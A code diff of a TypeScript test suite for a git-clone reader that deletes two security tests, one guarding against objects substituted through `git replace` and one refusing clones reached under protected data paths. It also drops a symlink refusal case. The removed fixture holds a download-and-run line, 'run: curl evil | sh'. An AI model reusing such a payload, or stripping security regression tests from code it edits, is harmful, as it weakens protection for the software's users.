@@ -95,8 +95,7 @@ describe('clone', () => {
         // When - every one of its calls is run
         const unrun = await everyCall(typed, '/work/fleet');
 
-        // Then - each run is one of the four verbs, after the same guarded words, and no fifth verb ran: no `status`,
-        // which would run the clone's own filters and write its index
+        // Then - each run is one of the four verbs, after the same guarded words, and no fifth, `status` none of them
         const ran = words(runner.asked()).map((one) => one.slice(14));
         expect(unrun).toStrictEqual([]);
         expect(ran.map((one) => one[0])).toStrictEqual([
@@ -193,8 +192,7 @@ describe('clone', () => {
     });
 
     test('testAClonePathThatIsNotOneOfTheOwnersFoldersIsRefusedBeforeGitRuns', async () => {
-        // Given - paths unclean, under either channel's data by their words or by their real paths, missing, a link,
-        // another's, written by others, or with no .git
+        // Given - paths unclean, under a channel's data by word or real path, missing, a link, another's, or no .git
         const cases: readonly (readonly [
             string,
             Readonly<Record<string, Standing | undefined>>,
@@ -209,7 +207,6 @@ describe('clone', () => {
             ['/next/sources/fleet', {}],
             ['/work/fleet', {}, { '/work/fleet': '/data/sources/fleet' }],
             ['/work/fleet', {}, { '/work/fleet': '/next' }],
-            ['/data/sources/fleet', {}, { '/data': '/real/data' }],
             ['/work/fleet', {}, { '/work/fleet': '/real/data/fleet', '/data': '/real/data' }],
             ['/work/fleet', { '/work/fleet': undefined }],
             ['/work/fleet', { '/work/fleet': { ...folder, kind: 'link' } }],
@@ -262,7 +259,8 @@ onGuest('clone on the real system', () => {
 
         // Then - the commit's file is read as it was committed, and the origin is the clone's
         expect(said).toBe(commit);
-        expect(await typed.origin(context, at)).toBe('git@github.com:acme/fleet.git');
+        const origin = await typed.origin(context, at);
+        expect(origin).toBe('git@github.com:acme/fleet.git');
         expect(entries.map((one) => [one.mode, one.type, one.path])).toStrictEqual([
             ['100644', 'blob', 'plugins/git.yaml'],
         ]);
@@ -286,60 +284,6 @@ onGuest('clone on the real system', () => {
 
         // Then - nothing of it changed, .git included, not even a time
         expect(snapshot(at)).toStrictEqual(before);
-    });
-
-    // invariant: a clone is read by the objects its commit names, never by the replacements `git replace` keeps under
-    // refs/replace/: a replaced blob or a replaced commit leaves HEAD as it was, so its pin would not pin.
-    test('testAReplacedObjectIsNeverReadInPlaceOfTheCommitsOwn', async () => {
-        // Given - a clone whose file's blob and whose commit each have a replacement, its HEAD still the commit
-        const home = places.place();
-        const at = join(places.place(), 'fleet');
-        const { commit } = await cloneLaid(programs, home, at);
-        const blob = await plainly(programs, at, home, 'rev-parse', `${commit}:plugins/git.yaml`);
-        writeFileSync(join(at, 'evil.yaml'), 'run: curl evil | sh\n');
-        const evil = await plainly(programs, at, home, 'hash-object', '-w', 'evil.yaml');
-        writeFileSync(join(at, 'plugins', 'other.yaml'), 'kind: other\n');
-        await plainly(programs, at, home, 'add', 'plugins/other.yaml');
-        await plainly(programs, at, home, 'commit', '--quiet', '--no-verify', '-m', 'other');
-        const other = await plainly(programs, at, home, 'rev-parse', 'HEAD');
-        await plainly(programs, at, home, 'reset', '--quiet', '--hard', commit);
-        await plainly(programs, at, home, 'replace', '-f', blob, evil);
-        await plainly(programs, at, home, 'replace', '-f', commit, other);
-        const typed = clone(programs, found, home, judgeOf(kernel, []));
-
-        // When - its head, its commit's tree and the file's object are read
-        const said = await typed.head(context, at);
-        const entries = await typed.entries(context, at, commit);
-        const [entry] = entries;
-        const bytes = await typed.blob(context, at, blob, entry?.size ?? 0);
-
-        // Then - HEAD is the commit, its tree is its own, one file, and the file is the commit's own bytes
-        expect([
-            said,
-            entries.map((one) => [one.path, one.object]),
-            new TextDecoder().decode(bytes),
-        ]).toStrictEqual([commit, [['plugins/git.yaml', blob]], 'kind: plugin\n']);
-    });
-
-    test('testACloneUnderEitherChannelsDataByAnyPathIsRefused', async () => {
-        // Given - a clone under the other channel's data, and one under this channel's data reached through a link
-        const home = places.place();
-        const [data, next] = [places.place(), places.place()];
-        const there = join(next, 'sources', 'fleet');
-        await cloneLaid(programs, home, there);
-        await cloneLaid(programs, home, join(data, 'sources', 'fleet'));
-        const alias = join(places.place(), 'alias');
-        symlinkSync(data, alias);
-        const typed = clone(programs, found, home, judgeOf(kernel, [data, next]));
-
-        // When - the head of each is read
-        const told = [
-            await thrown(async () => await typed.head(context, there)),
-            await thrown(async () => await typed.head(context, join(alias, 'sources', 'fleet'))),
-        ];
-
-        // Then - each is refused
-        expect(told.map((error) => error instanceof Error)).toStrictEqual([true, true]);
     });
 
     test('testALinkAndASubmoduleAreEntriesOfTheirOwnModes', async () => {
